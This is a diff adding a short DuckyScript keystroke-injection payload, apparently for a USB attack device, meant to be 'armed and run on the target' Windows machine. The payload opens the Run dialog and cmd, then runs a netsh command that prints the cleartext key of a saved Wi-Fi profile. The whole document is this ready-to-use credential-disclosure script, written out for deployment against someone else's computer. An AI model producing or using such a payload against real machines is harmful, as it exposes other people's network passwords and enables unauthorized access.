@@ -1,0 +1,13 @@
+REM TITLE: Shows the cleartext key of a saved Wi-Fi profile (edit the profile name first)
+REM OS: Windows 10/11
+REM RISK: low - no lasting change
+REM REQUIRES: Run dialog + cmd, Wi-Fi profile HomeWiFi (edit)
+REM USAGE: arm + run on the target; edit the SSID/profile name first
+DELAY 600
+GUI r
+DELAY 500
+STRING cmd
+ENTER
+DELAY 700
+STRING netsh wlan show profile name="HomeWiFi" key=clear | findstr /C:"Key Content"
+ENTER
